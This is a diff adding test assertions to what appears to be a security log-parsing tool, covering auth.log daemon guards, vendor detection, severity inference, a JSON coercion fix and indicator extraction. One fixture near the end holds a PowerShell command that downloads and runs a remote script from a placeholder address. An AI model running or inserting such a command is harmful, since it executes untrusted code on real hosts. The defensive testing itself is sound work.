+  // ── auth.log is a set of daemons, not a vendor ────────────────────────────
+  // The guard was the RFC-3164 shape and nothing else — that is EVERY BSD
+  // syslog line. Measured by calling it directly over the corpus: 157 records
+  // belonging to another vendor accepted, carrying 93 distinct program tags,
+  // against the 15 it legitimately wins (tags sshd/sudo/CRON/systemd). The set
+  // it should have tested was already declared in the same file, five lines
+  // above it, for this exact question on behalf of parseSyslog3164.
+  for (const [tag, body] of [
+    ["kernel", "[12345.678] TCP: request_sock_TCP: Possible SYN flooding on port 443"],
+    ["postfix/smtpd", "NOQUEUE: reject: RCPT from unknown[203.0.113.9]: 554 5.7.1 Access denied"],
+    ["slapd", "conn=1042 op=2 SEARCH RESULT tag=101 err=0 nentries=1"],
+    ["RT_FLOW", "RT_FLOW_SESSION_DENY: session denied 203.0.113.9/51234->10.0.0.8/22 junos-ssh"],
+    ["named", "client 10.0.0.5#51234: query: evil.example IN A + (10.0.0.53)"],
+    ["filterlog", "5,,,1000000103,igb0,match,block,in,4,0x0,,63,0,0,DF,6,tcp,60,203.0.113.9,10.0.0.8"],
+    ["haproxy", "10.0.0.5:51234 [09/Sep/2026:10:12:03.123] fe be/srv1 0/0/1/2/3 200 1234 - - ---- 1/1/0/0/0"],
+    ["dhcpd", "DHCPACK on 10.0.0.55 to 00:11:22:33:44:55 (laptop-7) via eth0"],
+  ] as Array<[string, string]>) {
+    ok(parseAuthLog(`Sep  9 10:12:03 host-01 ${tag}[42]: ${body}`) === null,
+      `3ef: a ${tag} line is not a Linux auth record`);
+  }
+  // The daemons that DO write auth.log must still parse — this narrowed the
+  // single broadest guard in the tree, so the keep-side matters more than usual.
+  for (const [tag, body] of [
+    ["sshd", "Accepted publickey for jsmith from 198.51.100.23 port 51234 ssh2: RSA SHA256:abcd"],
+    ["sshd", "Failed password for invalid user postgres from 203.0.113.99 port 55123 ssh2"],
+    ["sshd", "pam_unix(sshd:session): session opened for user jsmith(uid=1001) by (uid=0)"],
+    ["sudo", "  jsmith : TTY=pts/0 ; PWD=/home/jsmith ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx"],
+    ["CRON", "(root) CMD (/usr/local/bin/backup.sh >> /var/log/backup.log 2>&1)"],
+    ["su", "pam_unix(su:session): session opened for user root by jsmith(uid=1001)"],
+    ["systemd-logind", "New session 42 of user jsmith."],
+  ] as Array<[string, string]>) {
+    ok(parseAuthLog(`Sep  9 10:12:03 host-01 ${tag}[42]: ${body}`) !== null,
+      `3ef: …while a real ${tag} auth line still parses`);
+  }
+  // `systemd` is the tag on every service-lifecycle message on the host, so it
+  // is admitted only with session vocabulary — the thing that makes such a line
+  // an auth record at all.
+  ok(parseAuthLog("Oct 15 14:22:31 web01 systemd[1]: Started Session 42 of user root.") !== null,
+    `3ef: a systemd SESSION line is an auth record`);
+  ok(parseAuthLog("Oct 15 14:30:15 web01 systemd[1]: myapp.service: Main process exited, code=exited, status=1/FAILURE") === null,
+    `3ef: …while a systemd service-exit line is not`);
+
+  // ── A generic key is not an identity ──────────────────────────────────────
+  // `threat_type`, `uid` and `threat_id` name no product. Each of these three
+  // claimed records belonging to other vendors and won none of its own.
+  ok(parseIntSightsJson(JSON.stringify({ threat_type: "Malware", indicator: "evil.example",
+      confidence: 90, tags: ["qakbot"] })) === null,
+    `3ef: a bare threat_type is not an IntSights record`);
+  ok(parseIntSightsJson(JSON.stringify({ intsights_alert_id: "IS-88213", threat_type: "Phishing",
+      severity: "High" })) !== null,
+    `3ef: …while a named IntSights alert still parses`);
+  ok(parseCorelightB226Json(JSON.stringify({ event: "session.start", uid: "4e9f2a10-77aa-4c2e-9d3b",
+      code: "T2000I", user: "alice", login: "root" })) === null,
+    `3ef: a Teleport audit event's uid is not a Corelight record`);
+  ok(parseCorelightB226Json(JSON.stringify({ _path: "conn", uid: "CwLBn3xyz",
+      id: { orig_h: "10.0.0.5", resp_h: "203.0.113.9" } })) !== null,
+    `3ef: …while a Zeek conn record still parses`);
+  ok(parseIriusRiskJson(JSON.stringify({ threat_id: "T-88123", attack_type: "phishing",
+      recipient: "user@corp.com" })) === null,
+    `3ef: a bare threat_id is not an IriusRisk record`);
+  ok(parseIriusRiskJson(JSON.stringify({ iriusrisk_event: "countermeasure.updated",
+      threat_id: "T-1", severity: "high" })) !== null,
+    `3ef: …while a named IriusRisk event still parses`);
+
+  // ── The generic syslog fallback could not raise a warning ─────────────────
+  // `level` was hardcoded `info` in the branch that carries every un-vendored
+  // daemon, so `operation failed: disk error` arrived below the alerting floor —
+  // while the Go firehose graded the same line `error` from its own inferLevel.
+  ok(inferLevelFromText("operation failed: disk error") === "error", `3ef: an error body is error`);
+  ok(inferLevelFromText("disk warning: 90% full") === "warn", `3ef: a warning body is warn`);
+  ok(inferLevelFromText("Failed password for jdoe from 10.0.0.5") === "warn", `3ef: a failed credential is warn`);
+  ok(inferLevelFromText("backup completed in 42s") === "info", `3ef: an ordinary body stays info`);
+  // Verified against the Go function itself: FAILURE is deliberately NOT in its
+  // error vocabulary — the words are ones that state a severity, not ones that
+  // describe an outcome — so this stays info in both lanes.
+  ok(inferLevelFromText("myapp.service: Main process exited, code=exited, status=1/FAILURE") === "info",
+    `3ef: …and an outcome word is not a severity word (parity with Go inferLevel)`);
+  const bsdErr: any = parseLogLine("Sep  9 10:12:03 host-01 backupd[91]: operation failed: disk error");
+  ok(bsdErr?.parserUsed === "syslog3164-bsd" && bsdErr?.level === "error",
+    `3ef: the BSD-syslog fallback grades it (got ${bsdErr?.parserUsed}/${bsdErr?.level})`);
+  const bsdOk: any = parseLogLine("Sep  9 10:12:03 host-01 backupd[91]: backup completed in 42s");
+  ok(bsdOk?.parserUsed === "syslog3164-bsd" && bsdOk?.level === "info",
+    `3ef: …and leaves an ordinary line alone (got ${bsdOk?.parserUsed}/${bsdOk?.level})`);
+
+  // ── A guard that matched the month, again — and this one reaches ──────────
+  // `SEP\b` under /i matches `Sep`. The same defect was closed in parseSymantecEP
+  // last round, where a dispatch pre-filter contained it; this one has no
+  // pre-filter above it, so it DOES reproduce end to end. Measured over the
+  // corpus: 75 of the 302 records naming another month are claimed here once
+  // re-dated to September, taken from Proofpoint, CyberArk, Cisco ASA, ESET,
+  // Cofense, Windows Defender and others — and the message is composed from this
+  // parser's template, so each then asserts a risk verdict no device wrote.
+  // These two lines were found by this gate's OWN new BSD-syslog assertions
+  // failing on an unreverted tree.
+  for (const l of [
+    "Sep  9 10:12:03 host-01 backupd[91]: operation failed: disk error",
+    `Sep  9 10:12:03 web-01 nginx: 10.0.0.1 - - [09/Sep/2026:10:12:03 +0000] "GET / HTTP/1.1" 200 12`,
+    "Sep 15 03:00:01 db-02 postgres[441]: checkpoint complete: wrote 812 buffers",
+    "Sep  9 10:12:03 fw-01 strongswan: IKE_SA rekeyed with peer 203.0.113.9",
+  ]) {
+    ok(parseSymantecSEP(l) === null, `3ef: a September date is not a Symantec SEP record (${l.slice(22, 60)})`);
+    ok(String(parseLogLine(l)?.parserUsed) !== "symantec-sep",
+      `3ef: …and the chain does not file it as one (got ${parseLogLine(l)?.parserUsed})`);
+  }
+  // The product still parses, in September as in any other month.
+  for (const l of [
+    "Aug 12 10:00:00 sep01 SEP client: Risk name: Trojan.Gen.2, File: C:\\Temp\\a.exe, Action: Quarantine, Computer: WS-7",
+    "Sep 12 10:00:00 sep01 SEP client: Risk name: Trojan.Gen.2, Action: Quarantine, Computer: WS-7",
+    "Sep 12 10:00:00 sep01 Symantec Endpoint Protection: Risk name: Trojan.Gen.2, Action: Quarantine, Computer: WS-7",
+  ]) ok(parseSymantecSEP(l) !== null, `3ef: …while a real SEP record still parses (${l.slice(0, 34)})`);
+}
+
+// ── 3eg. One JSON field that made a record lose its vendor ──────────────────
+// `{"toString": null}` is ordinary, valid JSON. JSON.parse hands it back as an
+// own data property that SHADOWS Object.prototype.toString, so ANY coercion of
+// that object throws — and parsers coerce constantly. 724 of the 848
+// object-taking parsers throw on it, and because everything after the
+// dispatcher's JSON.parse runs inside ONE try, the throw aborts the whole JSON
+// chain and the record lands in generic `json`.
+{
+  // ── The restoration itself ────────────────────────────────────────────────
+  const poisoned = () => _restorePrimitiveCoercion(
+    JSON.parse('{"a":1,"toString":null,"nested":{"valueOf":"x","b":2}}'),
+    '{"a":1,"toString":null,"nested":{"valueOf":"x","b":2}}');
+  const p = poisoned();
+  ok(String(p) === "[object Object]", `3eg: a shadowed toString no longer breaks coercion`);
+  ok(`${p.nested}` === "[object Object]", `3eg: …at any depth`);
+  // The data is KEPT — the shadowing property is still readable, which matters
+  // because a parser may legitimately want the value under that key.
+  ok(p.toString === null && p.nested.valueOf === "x", `3eg: …and the logged values are untouched`);
+  ok(p.a === 1 && p.nested.b === 2, `3eg: …along with everything around them`);
+  // Nothing about the object's shape changes: Symbol.toPrimitive is not
+  // expressible in JSON, so it cannot collide with a logged key, and it is
+  // non-enumerable.
+  ok(JSON.stringify(p) === '{"a":1,"toString":null,"nested":{"valueOf":"x","b":2}}',
+    `3eg: …and the object still round-trips through JSON.stringify`);
+  ok(Object.keys(p).join(",") === "a,toString,nested", `3eg: …with its own keys unchanged`);
+  // An ordinary record is not walked at all — the raw text is tested first.
+  const plain = _restorePrimitiveCoercion(JSON.parse('{"a":1}'), '{"a":1}');
+  ok(plain.a === 1 && (Symbol.toPrimitive in plain) === false,
+    `3eg: an ordinary record is left exactly as parsed`);
+  // Arrays and self-referencing structures must not trip the walk.
+  const arr = _restorePrimitiveCoercion(JSON.parse('[{"toString":null}]'), '[{"toString":null}]');
+  ok(String(arr[0]) === "[object Object]", `3eg: …and an array element is reached`);
+
+  // ── End to end, on fields that are NOT the parser's identity ──────────────
+  // This is what makes it a defect rather than a guard declining: poisoning a
+  // TIMESTAMP or a PORT cost the record its vendor.
+  const cases: Array<[string, string, any]> = [
+    ["okta", "published", { published: "2026-09-09T10:12:03Z", eventType: "user.session.start",
+      actor: { alternateId: "jdoe@corp.example" }, client: { ipAddress: "203.0.113.9" },
+      outcome: { result: "FAILURE" }, displayMessage: "Max sign in attempts exceeded" }],
+    ["cloudtrail", "eventTime", { eventTime: "2026-09-09T10:12:03Z", eventSource: "s3.amazonaws.com",
+      eventName: "GetObject", awsRegion: "us-east-1", sourceIPAddress: "203.0.113.9",
+      userIdentity: { type: "IAMUser", userName: "jdoe" }, eventVersion: "1.08" }],
+    ["suricata", "dest_port", { timestamp: "2026-09-09T10:12:03.123456+0000", event_type: "alert",
+      src_ip: "203.0.113.9", src_port: 51234, dest_ip: "10.0.0.8", dest_port: 445, proto: "TCP",
+      alert: { signature: "ET TROJAN Observed", severity: 1, signature_id: 2019401 } }],
+  ];
+  for (const [expect, key, rec] of cases) {
+    const clean: any = parseLogLine(JSON.stringify(rec));
+    ok(String(clean?.parserUsed) === expect,
+      `3eg: the clean ${expect} record routes to ${expect} (got ${clean?.parserUsed})`);
+    const hit: any = parseLogLine(JSON.stringify({ ...rec, [key]: { toString: null } }));
+    ok(String(hit?.parserUsed) === expect,
+      `3eg: …and still does with a poisoned ${key} (got ${hit?.parserUsed})`);
+    // The columns detection reads must survive too, not just the routing.
+    ok(String(hit?.source) === String(clean?.source) && String(hit?.sourceIp) === String(clean?.sourceIp),
+      `3eg: …keeping source and sourceIp (${hit?.source}/${hit?.sourceIp})`);
+  }
+
+  // A field no parser reads must not take the record down either.
+  const spare: any = parseLogLine(JSON.stringify({
+    eventTime: "2026-09-09T10:12:03Z", eventSource: "s3.amazonaws.com", eventName: "GetObject",
+    awsRegion: "us-east-1", sourceIPAddress: "203.0.113.9", eventVersion: "1.08",
+    userIdentity: { type: "IAMUser", userName: "jdoe" },
+    someVendorExtraField: { toString: null },
+  }));
+  ok(String(spare?.parserUsed) === "cloudtrail",
+    `3eg: an unrelated poisoned field does not cost the vendor (got ${spare?.parserUsed})`);
+}
+
+// ── 3eh. A positional column trusted by index, and indicators suppressed ────
+{
+  // ── PAN-OS column 31 ──────────────────────────────────────────────────────
+  // The parser's own note says each of these late columns is "VALIDATED before
+  // it is used rather than trusted by index alone: if a firmware revision shifts
+  // the layout, the field is omitted instead of being labelled as something it
+  // is not." `severity` is checked against PAN-OS's five words and `threatid`
+  // against being a bare number — and `misc`, the URL/filename column, was not
+  // checked at all. Column 31 is `misc` on THREAT/WILDFIRE but a byte count on
+  // TRAFFIC, so a TRAFFIC record put `8452` into fields.requestUrl and into the
+  // message as `uri=8452`. Nine corpus records carried a non-URL there.
+  const panTraffic = "Jul  2 10:15:42 PA-3220 1,2026/07/02 10:15:42,013201001234,TRAFFIC,end,2561,"
+    + "2026/07/02 10:15:42,192.168.10.55,203.0.113.20,10.0.0.1,203.0.113.20,Allow-Web,,,ssl,vsys1,"
+    + "Trust,Untrust,ae1.10,ae2,Log-Forwarding,2026/07/02 10:15:42,105432,1,52344,443,45231,443,"
+    + "0x400000,tcp,allow,8452,4123,4329,42,2026/07/02 10:14:20,15,computer-and-internet-info,0,"
+    + "7233992456,0x0,192.168.0.0-192.168.255.255,United States,0,21,21,tcp-fin,0,0,0,0,,PA-3220,from-policy";
+  const t: any = parseLogLine(panTraffic);
+  ok(String(t?.parserUsed) === "paloalto", `3eh: the TRAFFIC record still parses (got ${t?.parserUsed})`);
+  ok(t?.fields?.requestUrl === undefined,
+    `3eh: a byte count from a TRAFFIC record is not a requestUrl (got ${JSON.stringify(t?.fields?.requestUrl)})`);
+  ok(!/uri=8452/.test(String(t?.message)),
+    `3eh: …and does not reach the message as a uri (${JSON.stringify(String(t?.message).slice(0, 90))})`);
+
+  // A URL in that column is still read — this validated a field, it did not
+  // disable it. PAN-OS writes the URL without a scheme.
+  const panUrl = "<14>Jul 02 14:24:05 PA-3220 1,2026/07/02 14:24:05,013201001234,THREAT,url,2561,"
+    + "2026/07/02 14:24:05,10.20.30.40,151.101.1.69,10.0.0.1,151.101.1.69,Allow-Web,,,web-browsing,"
+    + "vsys1,trust,untrust,ethernet1/2,ethernet1/1,Log-Forwarding,2026/07/02 14:24:05,98765,1,51234,"
+    + "443,0,0,0x400000,tcp,block-url,\"malware-site.example.com/payload.exe\",(9999),malware,"
+    + "informational,client-to-server,112233,0x0,United States,10.0.0.0-10.255.255.255,0";
+  const u: any = parseLogLine(panUrl);
+  ok(String(u?.fields?.requestUrl ?? "").includes("malware-site.example.com/payload.exe"),
+    `3eh: a real URL in misc still reaches requestUrl (got ${JSON.stringify(u?.fields?.requestUrl)})`);
+
+  // On a WILDFIRE verdict the same column is the FILE that was submitted, and a
+  // file name is not a URL that was requested — it has its own column.
+  const panWf = "Jul  2 10:46:33 PA-3220 1,2026/07/02 10:46:33,013201001234,THREAT,wildfire,2561,"
+    + "2026/07/02 10:46:33,10.0.0.90,203.0.113.150,10.0.0.1,203.0.113.150,Allow-Web,bwilson,,"
+    + "web-browsing,vsys1,Trust,Untrust,ae1.10,ae2,Log-Forwarding,2026/07/02 10:46:33,106400,1,"
+    + "52999,80,45300,80,0x400000,tcp,allow,\"invoice.exe\",Windows Executable(52020),any,"
+    + "informational,client-to-server,7233993400,0x0,United States,192.168.0.0-192.168.255.255,0,,"
+    + "0,malicious,,,,,,,,0,0,0,0,0,,PA-3220,,,,,0,,0,,N/A,malware,AppThreat-8790-8324,0x0";
+  const w: any = parseLogLine(panWf);
+  ok(String(w?.fields?.fileName ?? "").includes("invoice.exe"),
+    `3eh: a WILDFIRE file name goes to fileName (got ${JSON.stringify(w?.fields?.fileName)})`);
+  ok(!String(w?.fields?.requestUrl ?? "").includes("invoice.exe"),
+    `3eh: …and not to requestUrl (got ${JSON.stringify(w?.fields?.requestUrl)})`);
+
+  // ── A parser publishing one indicator suppressed the sweep ────────────────
+  // `if (result.iocs == null)` meant any parser-published indicator turned the
+  // post-parse sweep off completely. Six vulnerability scanners publish the
+  // package hash, so the CVE — the indicator on a vulnerability finding — was
+  // dropped.
+  const trivy: any = parseLogLine(JSON.stringify({
+    SchemaVersion: 2, ArtifactName: "acme/payments-api:1.4.2", ArtifactType: "container_image",
+    Results: [{ Target: "acme/payments-api:1.4.2 (debian 12.5)", Class: "os-pkgs", Type: "debian",
+      Vulnerabilities: [{ VulnerabilityID: "CVE-2024-2961", PkgName: "libc6",
+        InstalledVersion: "2.36-9+deb12u4", Severity: "HIGH",
+        Title: "glibc: iconv buffer overflow",
+        Digest: "sha256:4f1a2b3c4d5e6f708192a3b4c5d6e7f8091a2b3c4d5e6f708192a3b4c5d6e7f8" }] }],
+  }));
+  const tIocs = (trivy?.iocs ?? []).map(String);
+  ok(tIocs.some((s: string) => s === "cve:CVE-2024-2961"),
+    `3eh: a scanner's CVE survives alongside the hash it publishes (${JSON.stringify(tIocs)})`);
+
+  // …and a SharePoint sharing event keeps both the document that left and the
+  // actor the sweep finds.
+  const sp: any = parseLogLine(JSON.stringify({
+    CreationTime: "2026-07-21T09:45:33", Id: "e5f6a7b8-c9d0-1e2f-3a4b-5c6d7e8f9012",
+    Operation: "AnonymousLinkCreated", RecordType: 14, UserId: "jdoe@example.com",
+    Workload: "SharePoint", ClientIP: "203.0.113.55",
+    ObjectId: "https://example.sharepoint.com/sites/finance/Shared Documents/Q3-Forecast.xlsx",
+    SiteUrl: "https://example.sharepoint.com/sites/finance", SourceFileName: "Q3-Forecast.xlsx",
+  }));
+  const spIocs = (sp?.iocs ?? []).map(String);
+  ok(spIocs.some((s: string) => s.includes("Q3-Forecast.xlsx")),
+    `3eh: the document that left the tenant is an indicator (${JSON.stringify(spIocs)})`);
+  ok(spIocs.some((s: string) => s === "email:jdoe@example.com"),
+    `3eh: …and the sweep still contributes alongside it`);
+  // The space is encoded, so what is published is a URL that can be fetched.
+  ok(spIocs.some((s: string) => s.includes("%20") && !/ /.test(s)),
+    `3eh: …with its spaces encoded rather than left mid-URL`);
+  // The site URL is a strict prefix of the document URL, so it is not a second
+  // observable — the merge drops it as the fragment rule requires.
+  ok(!spIocs.includes("url:https://example.sharepoint.com/sites/finance"),
+    `3eh: …and the site it lives in is not published as a separate indicator`);
+
+  // The fragment rule itself: a message truncated mid-URL must not mint one.
+  const ps: any = parseLogLine("<134>Sep  9 10:12:03 WS-9 Microsoft-Windows-PowerShell[4104]: "
+    + "Creating Scriptblock text (1 of 1): IEX (New-Object Net.WebClient)"
+    + ".DownloadString('http://203.0.113.5/payload.ps1')");
+  const psIocs = (ps?.iocs ?? []).map(String);
+  ok(!psIocs.some((s: string) => /^url:https?:\/\/[\d.]+$/.test(s) || s === "url:http://203.0"),
+    `3eh: a URL cut by a message length cap is not published as an indicator (${JSON.stringify(psIocs)})`);
 }
 
 console.log(`\n${passed} passed, ${failed} failed`);
